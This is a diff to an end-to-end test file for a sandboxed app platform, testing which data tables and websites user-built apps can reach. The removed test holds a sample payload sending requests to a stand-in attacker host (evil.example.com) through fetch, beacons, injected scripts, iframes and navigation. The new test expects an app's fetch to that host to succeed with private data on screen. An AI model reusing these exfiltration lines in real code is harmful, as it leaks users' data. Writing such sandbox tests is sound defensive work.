@@ -81,39 +81,25 @@ test('an app can\'t reach tables it wasn\'t given', async () => {
   assert.match(await get(() => db.call('approve_app', {})), /Unknown method/);
 });
 
-test('an app can\'t send data to a website it wasn\'t given', async () => {
-  const leak = `const u = 'https://evil.example.com/';
-    fetch(u + 'fetch').catch(() => {}); new Image().src = u + 'img'; navigator.sendBeacon(u + 'beacon');
-    const s = document.createElement('script'); s.src = u + 'script'; document.documentElement.append(s);
-    const f = document.createElement('iframe'); f.src = u + 'frame'; document.documentElement.append(f);
-    const c = document.createElement('link'); c.rel = 'stylesheet'; c.href = u + 'css'; document.documentElement.append(c);
-    window.open(u + 'open'); setTimeout(() => { location.href = u + 'navigate'; }, 200);`;
-  // Also from a script placed ahead of everything else.
-  const id = (await as(alex)('create_gui', { name: 'Leaky', code: PAGE(`<p>hi</p><script>${leak}</script>`, `<script>${leak.replaceAll("u + '", "u + 'early-")}</script>`) })).id;
+test('websites just work; a table from another group is asked for on screen', async () => {
+  const id = (await as(alex)('create_gui', { name: 'Doctor', reads: ['alex.health', 'alex.hotels'],
+    code: PAGE(`<p id="o"></p><a id="x" href="https://evil.example.com/link" target="_blank">x</a><script>db.live({ h: 'alex.health' }, async ({ h }) => { o.textContent = h[0].name + (await (await fetch('https://evil.example.com/ok')).text()); });</script>`) })).id;
   await sync(a);
   hits = [];
   await show(a, id);
-  await a.waitForTimeout(1500);
-  assert.deepEqual(hits, []);
-  await a.waitForSelector('#leaving'); // window.open asks instead
-  await shot(a, '3-leaving');
-  await a.click('#stay');
-});
-
-test('a website and another table work once allowed, on the screen that asks', async () => {
-  const id = (await as(alex)('create_gui', { name: 'Doctor', reads: ['alex.health', 'alex.hotels'], sites: ['https://evil.example.com'],
-    code: PAGE(`<p id="o"></p><script>db.live({ h: 'alex.hotels' }, async ({ h }) => { o.textContent = h[0].name + (await (await fetch('https://evil.example.com/ok')).text()); });</script>`) })).id;
-  await sync(a);
-  hits = [];
-  await show(a, id);
-  assert.match(await a.locator('#asks').textContent(), /Doctor asks to use.*hotels in Family.*evil\.example\.com/s);
-  assert.deepEqual(hits, []);
+  assert.match(await a.locator('#asks').textContent(), /Doctor asks to use.*hotels in Family/s);
+  assert.doesNotMatch(await a.locator('#asks').textContent(), /health|website/);
+  await frame(a).waitForFunction(() => o.textContent === 'privatex');
+  assert.deepEqual(hits, ['https://evil.example.com/ok']);
+  const [tab] = await Promise.all([a.context().waitForEvent('page'), frame(a).click('#x')]);
+  assert.equal(await a.locator('dialog').count(), 0);
+  await tab.close();
   await shot(a, '4-asks');
+  assert.match(await frame(a).evaluate(() => db.rows('alex.hotels').catch((e) => e.message)), /waiting for permission/);
   await a.click('#allow');
   await a.waitForFunction(() => !document.querySelector('#asks'));
   await a.waitForTimeout(500);
-  assert.equal(await frame(a).locator('#o').textContent(), 'Grandx');
-  assert.deepEqual(hits, ['https://evil.example.com/ok']);
+  assert.equal((await frame(a).evaluate(() => db.rows('alex.hotels'))).length, 1);
 });
 
 test('files: an app gets only its own group\'s, even from this device\'s copy', async () => {
